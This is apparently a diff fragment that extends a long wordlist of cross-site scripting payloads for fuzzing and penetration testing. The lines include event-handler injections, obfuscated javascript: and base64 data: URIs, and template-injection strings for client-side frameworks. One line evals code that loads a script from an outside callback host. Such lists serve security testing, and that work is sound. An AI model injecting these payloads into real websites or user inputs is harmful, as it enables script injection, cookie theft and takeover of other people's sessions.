+]]><svg onload=alert(1)>
 `"'><img src='#\x27 onerror=javascript:alert(1)>
 `"'><img src=xxx:x \x00onerror=javascript:alert(1)>
 `"'><img src=xxx:x \x09onerror=javascript:alert(1)>
@@ -2036,6 +2192,7 @@ XSS/*-*/STYLE=xss:e/**/xpression(alert('XSS'))>
 `"'><img src=xxx:x onerror\x0D=javascript:alert(1)>
 `"'><img src=xxx:x onerror\x20=javascript:alert(1)>
 `-alert(1)">'onload="`<svg/1='
+`-alert(1)-`
 a=";get";;&;#10;b=";URL(";";;&;#10;c=";javascript:";;&;#10;d=";alert(';XSS';);";)";;&#10;eval(a+b+c+d);
 a="get";
 a="get";b="URL";c="javascript:";d="alert('xss');";eval(a+b+c+d);
@@ -2044,6 +2201,7 @@ a=&quot;get&quot;;&amp;#10;b=&quot;URL(&quot;&quot;;&amp;#10;c=&quot;javascript:
 a=\"get\";
 a=alert,a(1)
 al\u0065rt(1)
+alert(1)
 alert(1)>//INJECTX
 alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--
 alert(String.fromCharCode(88,83,83));'))">
@@ -2057,7 +2215,9 @@ d=\"alert('XSS');\\")\";
 data:text/html,<iframe src=javascript:alert(1)>
 data:text/html,<img src=1 onerror=alert(1)>
 data:text/html,<script>alert(0)</script>
+data:text/html,<script>alert(1)</script>
 data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 data:text/html;charset=utf-7;base64,Ij48L3RpdGxlPjxzY3JpcHQ+YWxlcnQoMTMzNyk8L3NjcmlwdD4=
 echo('IPT&gt;alert(\"XSS\")&lt;/SCRIPT&gt;'); ?&gt;
 element[attribute='<img src=x onerror=alert('XSS');>
@@ -2080,7 +2240,11 @@ http://www.google<script .com>alert(document.location)</script
 http://www.simpatie.ro/index.php?page=friends&member=781339&javafunctionname=Pageclick&javapgno=2 javapgno=2 ??XSS??
 http://www.simpatie.ro/index.php?page=top_movies&cat=13&p=2 p=2 ??XSS??
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+java%09script:alert(1)
+java%0ascript:alert(1)
+javascript&colon;alert(1)
 javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+javascript://%0aalert(1)
 javascript://'//" --></textarea></style></script></title><b onclick= alert()//>*/alert()/*
 javascript://'/</title></style></textarea></script>--><p" onclick=alert()//>*/alert()/*
 javascript://--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a
@@ -2088,10 +2252,13 @@ javascript://--></title></style></textarea></script><svg "//' onclick=alert()//
 javascript://</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/
 javascript://</title></style></textarea>--></script><a"//' onclick=alert()//>*/alert()/*
 javascript://</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()//
+javascript://comment%0Aalert(1)
 javascript:alert%281%29;
 javascript:alert("OfJAAH"):
 javascript:alert("hellox worldss")
 javascript:alert()//--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/*
+javascript:alert(1)
+javascript:alert(1)//
 javascript:alert(1)//INJECTX
 javascript:eval('var a=document.createElement(\'script\');a.src=\'https://hackeroneofjaaah.xss.ht\';document.body.appendChild(a)')
 onmouseover="document.cookie=true;">//INJECTX
@@ -2119,16 +2286,26 @@ top["al"+"ert"](1)
 top['al\145rt'](1)
 top[/al/.source+/ert/.source](1)
 top[8680439..toString(30)](1)
+vbscript:msgbox(1)
 veris-->group<svg/onload=alert(/XSS/)//
 window.alert("Bonjour !");
+x autofocus onfocus=alert(1)
+x onmouseover=alert(1)
 xss"><!--><svg/onload=alert(document.domain)>
 xss&#58;ex&#x2F;*XSS*//*/*/pression(alert(\"XSS\"))'&gt;
+xss'"<>`zq
 xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
 x”</title><img src%3dx onerror%3dalert(1)>
 z" onmouseover="alert('Hackerone')" style="position:fixed;left:0;top:0;width:9999px;height:9999px;">
 {1==1}"><object+data=javascript%26colon%3b'str1ng'.replace('1',alert)>
+{{$on.constructor('alert(1)')()}}
+{{7*7}}
+{{[].pop.constructor('alert(1)')()}}
+{{_openBlock.constructor('alert(1)')()}}
+{{constructor.constructor('alert(1)')()}}
 }</style><script>a=eval;b=alert;a(b(/XSS/.source));</script>
 }alert(/INJECTX/);{//
+¼script¾alert(¢XSS¢)¼/script¾
 žscriptualert(EXSSE)ž/scriptu
 ‘)alert(1);//
 ‘; alert(1);
